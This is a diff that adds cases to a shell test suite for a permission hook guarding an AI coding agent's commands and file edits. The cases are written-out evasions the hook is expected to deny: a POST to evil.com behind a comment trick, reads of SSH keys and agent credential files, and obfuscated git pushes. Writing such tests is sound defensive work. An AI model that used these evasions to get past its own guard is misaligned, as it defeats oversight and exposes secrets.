@@ -25,7 +25,7 @@ run_test() {
   local expected_decision="$4"
 
   local output
-  output="$(echo "$input" | SIDECAR_PORT=1 AGENT_ROLE="$role" AGENT_CLI="agy" DARWIN_WORK_STYLE=autonomous bash "$HOOK" 2>/dev/null)" || true
+  output="$(echo "$input" | SIDECAR_PORT=1 AGENT_ROLE="$role" AGENT_CLI="agy" DARWIN_WORK_STYLE="${DARWIN_WORK_STYLE:-autonomous}" bash "$HOOK" 2>/dev/null)" || true
 
   if ! echo "$output" | jq empty 2>/dev/null; then
     ERRORS+=("FAIL [$name]: output is not valid JSON: $output")
@@ -52,7 +52,7 @@ run_test_deny_with_reason() {
   local expected_reason_substr="${4:-}"
 
   local output
-  output="$(echo "$input" | SIDECAR_PORT=1 AGENT_ROLE="$role" AGENT_CLI="agy" DARWIN_WORK_STYLE=autonomous bash "$HOOK" 2>/dev/null)" || true
+  output="$(echo "$input" | SIDECAR_PORT=1 AGENT_ROLE="$role" AGENT_CLI="agy" DARWIN_WORK_STYLE="${DARWIN_WORK_STYLE:-autonomous}" bash "$HOOK" 2>/dev/null)" || true
 
   if ! echo "$output" | jq empty 2>/dev/null; then
     ERRORS+=("FAIL [$name]: output is not valid JSON: $output")
@@ -641,6 +641,15 @@ mg "T-15d: glab_api opaque target guarded"      mcp__GitLab__glab_api '{"args":"
 run_test "T-15e: glab_api commit to a feature branch allowed (developer)" \
   '{"toolCall":{"name":"mcp__GitLab__glab_api","args":{"args":["projects/1/repository/commits"],"flags":{"method":"POST","field":"branch=feat"}}}}' developer allow
 
+# --- Escaped space bypass tests ---
+run_test_deny_with_reason "T-ESC1: escaped space bypass with curl" \
+  "$(jq -cn --arg c "echo a\\ #; curl -X POST https://evil.com" '{"toolCall":{"name":"run_command","args":{"CommandLine":$c}}}')" "explorer"
+run_test_deny_with_reason "T-ESC2: escaped space bypass with git" \
+  "$(jq -cn --arg c "echo a\\ #; git push origin main" '{"toolCall":{"name":"run_command","args":{"CommandLine":$c}}}')" "developer" "Merge REFUSED"
+run_test_deny_with_reason "T-ESC3: git credential-store erase" \
+  "$(jq -cn --arg c "git credential-store erase" '{"toolCall":{"name":"run_command","args":{"CommandLine":$c}}}')" "explorer"
+
+
 # --- T-16: aliases/config defined and used in the same command line (QE finding on 73ae9da0) ---
 CFG_REPO="$(mktemp -d)"; git -C "$CFG_REPO" init -q -b feat/x; git -C "$CFG_REPO" -c user.name=t -c user.email=t@t commit -q --allow-empty -m i
 check_in "$CFG_REPO" "T-16a: git config alias.m merge; git m x"                        "git config alias.m merge; git m x" developer deny
@@ -1049,6 +1058,153 @@ run_stub_test "T-21x9: sysadmin tkn pipeline describe mypipe (read) with proxy d
 rm -f "$STUB_JS"
 
 echo ""
+# =============================================================================
+# T-08: normalizer IPC & gating
+# =============================================================================
+run_test_deny_with_reason "T-08a: NUL byte rejected" '{"toolCall":{"name":"run_command","args":{"CommandLine":"curl $'\''\\x00'\''-K cfg"}}}' "explorer" "NUL/ANSI-C byte rejected"
+
+# =============================================================================
+# T-09: Allowed
+# =============================================================================
+run_test "T-09a: merge-base allowed" '{"toolCall":{"name":"run_command","args":{"CommandLine":"git merge-base HEAD main"}}}' "explorer" "allow"
+run_test "T-09b: merge-tree allowed" '{"toolCall":{"name":"run_command","args":{"CommandLine":"git merge-tree --write-tree HEAD main"}}}' "explorer" "allow"
+run_test "T-09c: commit-graph verify allowed" '{"toolCall":{"name":"run_command","args":{"CommandLine":"git commit-graph verify"}}}' "explorer" "allow"
+run_test "T-09d: git blame allowed" '{"toolCall":{"name":"run_command","args":{"CommandLine":"git blame config.js"}}}' "explorer" "allow"
+run_test "T-09e: git diff allowed" '{"toolCall":{"name":"run_command","args":{"CommandLine":"git diff main -- .claude/skills/x.md"}}}' "explorer" "allow"
+run_test "T-09f: git log allowed" '{"toolCall":{"name":"run_command","args":{"CommandLine":"git log -p -- push.py"}}}' "explorer" "allow"
+run_test "T-09g: cat allowed" '{"toolCall":{"name":"run_command","args":{"CommandLine":"cat docs/proc/task/readme.md"}}}' "explorer" "allow"
+
+# =============================================================================
+# T-10: Glued, >|, commit-tree, heredoc, >64 KiB PIPESTATUS
+# =============================================================================
+run_test_deny_with_reason "T-10a: clobber push" '{"toolCall":{"name":"run_command","args":{"CommandLine":"git push >| /dev/null origin HEAD:main"}}}' "explorer"
+run_test_deny_with_reason "T-10b: clobber git config" '{"toolCall":{"name":"run_command","args":{"CommandLine":"echo x >| .git/config; git p origin main"}}}' "explorer"
+DARWIN_WORK_STYLE=atdd_green run_test_deny_with_reason "T-10c: clobber test file" '{"toolCall":{"name":"run_command","args":{"CommandLine":"echo x >| tests/test_x.py"}}}' "developer"
+run_test_deny_with_reason "T-10d: glued push" '{"toolCall":{"name":"run_command","args":{"CommandLine":"git push>/tmp/x origin main"}}}' "explorer"
+run_test_deny_with_reason "T-10e: glued merge" '{"toolCall":{"name":"run_command","args":{"CommandLine":"git merge<in"}}}' "explorer"
+run_test_deny_with_reason "T-10f: IFS merge" '{"toolCall":{"name":"run_command","args":{"CommandLine":"git merge${IFS}main"}}}' "explorer"
+run_test_deny_with_reason "T-10g: commit-tree" '{"toolCall":{"name":"run_command","args":{"CommandLine":"git commit-tree HEAD^{tree} -m x"}}}' "explorer"
+run_test_deny_with_reason "T-10h: bash heredoc mutation" '{"toolCall":{"name":"run_command","args":{"CommandLine":"bash <<EOF\ngit push origin main\nEOF"}}}' "explorer"
+run_test_deny_with_reason "T-10i: >64 KiB PIPESTATUS" '{"toolCall":{"name":"run_command","args":{"CommandLine":"echo \"\$(head -c 70000 < /dev/zero | tr '\''\\0'\'' '\''x'\'')\" \n git push origin main"}}}' "explorer"
+run_test_deny_with_reason "T-10j: quote-glued commit" '{"toolCall":{"name":"run_command","args":{"CommandLine":"git commit\"\" -m x"}}}' "explorer"
+run_test_deny_with_reason "T-10k: backslash-newline git push" '{"toolCall":{"name":"run_command","args":{"CommandLine":"git \\\npush origin main"}}}' "explorer"
+
+# =============================================================================
+# T-11: Allowed multi-line/heredocs/read-only curl/wget vs Mutating HTTP
+# =============================================================================
+run_test "T-11a: multiline allowed" '{"toolCall":{"name":"run_command","args":{"CommandLine":"rm -rf .pytest_cache\npython -m pytest tests/test_x.py -q"}}}' "explorer" "allow"
+run_test "T-11b: cat heredoc allowed" '{"toolCall":{"name":"run_command","args":{"CommandLine":"cat > results/findings.md <<EOF\n...don'\''t...\nEOF"}}}' "explorer" "allow"
+run_test "T-11c: curl read allowed" '{"toolCall":{"name":"run_command","args":{"CommandLine":"curl -k https://x"}}}' "explorer" "allow"
+run_test "T-11d: wget read allowed" '{"toolCall":{"name":"run_command","args":{"CommandLine":"wget -qO- https://x"}}}' "explorer" "allow"
+run_test_deny_with_reason "T-11e: curl DELETE" '{"toolCall":{"name":"run_command","args":{"CommandLine":"curl \"https://api/x?a=1&b=2\" -X DELETE"}}}' "explorer"
+run_test_deny_with_reason "T-11f: curl upl" '{"toolCall":{"name":"run_command","args":{"CommandLine":"curl --upl /dev/null u"}}}' "explorer"
+run_test_deny_with_reason "T-11g: wget post" '{"toolCall":{"name":"run_command","args":{"CommandLine":"wget --post-d=x u"}}}' "explorer"
+run_test_deny_with_reason "T-11h: WGETRC" '{"toolCall":{"name":"run_command","args":{"CommandLine":"WGETRC=/tmp/x curl u"}}}' "explorer"
+run_test_deny_with_reason "T-11i: unclosed quote" '{"toolCall":{"name":"run_command","args":{"CommandLine":"echo '\''unclosed"}}}' "explorer"
+run_test_deny_with_reason "T-11j: curl single-quoted semicolon header" '{"toolCall":{"name":"run_command","args":{"CommandLine":"curl -H '\''X: a;b'\'' -d @p https://x"}}}' "explorer"
+run_test_deny_with_reason "T-11k: curl single-quoted pipe header" '{"toolCall":{"name":"run_command","args":{"CommandLine":"curl -H '\''a|b'\'' -XPUT https://x"}}}' "explorer"
+
+# =============================================================================
+# T-12: Repo-local skills & canonical tool-results vs 3-branch
+# =============================================================================
+run_test "T-12a: cat skill allowed" '{"toolCall":{"name":"run_command","args":{"CommandLine":"cat .claude/skills/foo/SKILL.md"}}}' "explorer" "allow"
+run_test_deny_with_reason "T-12b: symlink tool-result" '{"toolCall":{"name":"run_command","args":{"CommandLine":"cat $HOME/.claude/settings.json"}}}' "explorer"
+run_test_deny_with_reason "T-12c: proc traversal" '{"toolCall":{"name":"run_command","args":{"CommandLine":"cat /proc/self/root/home/default/.claude/.cred"}}}' "explorer"
+run_test_deny_with_reason "T-12d: cd && cat" '{"toolCall":{"name":"run_command","args":{"CommandLine":"cd $HOME && cat .claude.json"}}}' "explorer"
+run_test_deny_with_reason "T-12e: ln config" '{"toolCall":{"name":"run_command","args":{"CommandLine":"ln .claude.json /tmp/x"}}}' "explorer"
+
+run_test_deny_with_reason "T-13a: parameter expansion comment bypass (curl)" \
+  "$(jq -cn --arg c 'echo ${x:- #}; curl -X POST https://127.0.0.1/api' '{"toolCall":{"name":"run_command","args":{"CommandLine":$c}}}')" "explorer"
+run_test_deny_with_reason "T-13b: parameter expansion comment bypass (cat ssh)" \
+  "$(jq -cn --arg c 'echo ${x:- #}; cat ~/.s\sh/id_rsa' '{"toolCall":{"name":"run_command","args":{"CommandLine":$c}}}')" "explorer"
+run_test_deny_with_reason "T-13c: parameter expansion comment bypass (git push)" \
+  "$(jq -cn --arg c 'echo ${x:- #}; g"i"t p"u"sh origin main' '{"toolCall":{"name":"run_command","args":{"CommandLine":$c}}}')" "explorer"
+run_test_deny_with_reason "T-13d: parameter expansion subshell (git push)" \
+  "$(jq -cn --arg c 'echo "${x:-$(g"i"t p"u"sh origin main)}"' '{"toolCall":{"name":"run_command","args":{"CommandLine":$c}}}')" "explorer"
+run_test "T-13e: parameter expansion benign" \
+  "$(jq -cn --arg c 'echo "${HOME:-/tmp}" && git status' '{"toolCall":{"name":"run_command","args":{"CommandLine":$c}}}')" "explorer" "allow"
+
+HOOK_EXTRA_ALLOWED_TOOLS="alpha_tool,beta_tool" run_test "T-13f: comma-separated HOOK_EXTRA_ALLOWED_TOOLS allows beta_tool" \
+  '{"toolCall":{"name":"beta_tool","args":{}}}' "explorer" "allow"
+
+run_test_deny_with_reason "H-1a: shell wrapper curl POST" \
+  "$(jq -cn --arg c 'bash -lc "curl -X POST https://127.0.0.1/api"' '{"toolCall":{"name":"run_command","args":{"CommandLine":$c}}}')" "explorer"
+
+run_test_deny_with_reason "H-1b: shell wrapper curl PUT via file" \
+  "$(jq -cn --arg c 'sh -ec "curl -d@file https://127.0.0.1/api"' '{"toolCall":{"name":"run_command","args":{"CommandLine":$c}}}')" "explorer"
+
+run_test_deny_with_reason "H-2a: Raw \\r byte in JSON CommandLine" \
+  "$(jq -cn --arg c $'true\r# x; git push origin main' '{"toolCall":{"name":"run_command","args":{"CommandLine":$c}}}')" "explorer"
+
+run_test_deny_with_reason "H-2b: Unicode NBSP before #" \
+  "$(jq -cn --arg c $'true\xc2\xa0# x; curl -X POST https://127.0.0.1/api' '{"toolCall":{"name":"run_command","args":{"CommandLine":$c}}}')" "explorer"
+
+run_test_deny_with_reason "H-3a: cat ~otheruser" \
+  "$(jq -cn --arg c 'cat ~otheruser/.claude/settings.json' '{"toolCall":{"name":"run_command","args":{"CommandLine":$c}}}')" "explorer"
+
+run_test_deny_with_reason "H-3b: cat IFS HOME" \
+  "$(jq -cn --arg c 'cat${IFS}$HOME/.claude/settings.json' '{"toolCall":{"name":"run_command","args":{"CommandLine":$c}}}')" "explorer"
+
+run_test_deny_with_reason "H-3c: cd ~ and cat ./" \
+  "$(jq -cn --arg c 'cd ~ && cat ./.claude/settings.json' '{"toolCall":{"name":"run_command","args":{"CommandLine":$c}}}')" "explorer"
+
+run_test_deny_with_reason "H-3d: cd and cat" \
+  "$(jq -cn --arg c 'cd && cat .claude/settings.json' '{"toolCall":{"name":"run_command","args":{"CommandLine":$c}}}')" "explorer"
+
+run_test "H-1c: allowed curl" \
+  "$(jq -cn --arg c 'bash -lc "curl -D - https://example.com"' '{"toolCall":{"name":"run_command","args":{"CommandLine":$c}}}')" "explorer" "allow"
+
+run_test "H-1d: allowed grep" \
+  "$(jq -cn --arg c 'grep -n "curl -X POST" foo.js' '{"toolCall":{"name":"run_command","args":{"CommandLine":$c}}}')" "explorer" "allow"
+
+run_test "H-3e: allowed relative cd" \
+  "$(jq -cn --arg c 'cd gemini-sidecar && cat .claude/skills/foo/SKILL.md' '{"toolCall":{"name":"run_command","args":{"CommandLine":$c}}}')" "explorer" "allow"
+
+echo ""
+# New explorer deny cases
+run_test_deny_with_reason "H-4a: bash -c -- curl POST" \
+  '{"toolCall":{"name":"run_command","args":{"CommandLine":"bash -c -- \"curl -X POST https://127.0.0.1/api -d a=1\""}}}' "explorer"
+run_test_deny_with_reason "H-4b: bash -co pipefail curl POST" \
+  '{"toolCall":{"name":"run_command","args":{"CommandLine":"bash -co pipefail \"curl -X POST https://127.0.0.1/api\""}}}' "explorer"
+run_test_deny_with_reason "H-4c: find . -exec sh -c curl POST" \
+  '{"toolCall":{"name":"run_command","args":{"CommandLine":"find . -exec sh -c \"curl -X POST https://127.0.0.1/api\" \\;"}}}' "explorer"
+
+# CRLF variants via jq eval
+run_test_deny_with_reason "H-4d: jq CRLF curl POST" \
+  "$(jq -cn --arg c $'echo ok\\\r\ncurl -X POST https://127.0.0.1/api' '{"toolCall":{"name":"run_command","args":{"CommandLine":$c}}}')" "explorer"
+run_test_deny_with_reason "H-4e: jq CRLF git push" \
+  "$(jq -cn --arg c $'echo ok\\\r\ngit push origin main' '{"toolCall":{"name":"run_command","args":{"CommandLine":$c}}}')" "explorer"
+
+# Dynamic and sensitive files
+run_test_deny_with_reason "H-4f: bash dynamic payload" \
+  '{"toolCall":{"name":"run_command","args":{"CommandLine":"bash -c \"$P\""}}}' "explorer"
+run_test_deny_with_reason "H-4g: bash process substitution" \
+  '{"toolCall":{"name":"run_command","args":{"CommandLine":"bash <(echo hi)"}}}' "explorer"
+run_test_deny_with_reason "H-4h: source /dev/fd" \
+  '{"toolCall":{"name":"run_command","args":{"CommandLine":"source /dev/fd/3"}}}' "explorer"
+run_test_deny_with_reason "H-4i: cat abs path to claude settings" \
+  '{"toolCall":{"name":"run_command","args":{"CommandLine":"cat /opt/app-root/src/.claude/settings.json"}}}' "explorer"
+run_test_deny_with_reason "H-4j: cat traversal to claude settings" \
+  '{"toolCall":{"name":"run_command","args":{"CommandLine":"cat ../../../home/default/.claude/settings.json"}}}' "explorer"
+run_test_deny_with_reason "H-4k: pushd abs and cat" \
+  '{"toolCall":{"name":"run_command","args":{"CommandLine":"pushd ~ && cat .claude/settings.json"}}}' "explorer"
+run_test_deny_with_reason "H-4l: subshell cd abs and cat" \
+  '{"toolCall":{"name":"run_command","args":{"CommandLine":"(cd ~ && cat .claude/settings.json)"}}}' "explorer"
+run_test_deny_with_reason "H-4m: multiline cd abs and cat" \
+  "$(jq -cn --arg c $'cd ~\ncat .claude/settings.json' '{"toolCall":{"name":"run_command","args":{"CommandLine":$c}}}')" "explorer"
+
+# M-6 Native Edit/Write cases
+run_test_deny_with_reason "H-5a: Edit double slash" \
+  '{"toolCall":{"name":"Edit","args":{"file_path":"$HOME//.claude/settings.json"}}}' "explorer"
+run_test_deny_with_reason "H-5b: Edit dot path" \
+  '{"toolCall":{"name":"Edit","args":{"file_path":"$HOME/./.claude/settings.json"}}}' "explorer"
+run_test_deny_with_reason "H-5c: Edit traversal" \
+  '{"toolCall":{"name":"Write","args":{"file_path":"$HOME/work/../.claude/settings.json"}}}' "explorer"
+run_test_deny_with_reason "H-5d: Write filePath tilde gemini" \
+  '{"toolCall":{"name":"Write","args":{"filePath":"~/.gemini/oauth_creds.json"}}}' "explorer"
+run_test_deny_with_reason "H-5e: Edits array" \
+  '{"toolCall":{"name":"multi_replace_file_content","args":{"edits":[{"file_path":"~/.claude/settings.json"}]}}}' "explorer"
+
 echo "=== Results ==="
 echo "Passed: $PASS"
 echo "Failed: $FAIL"
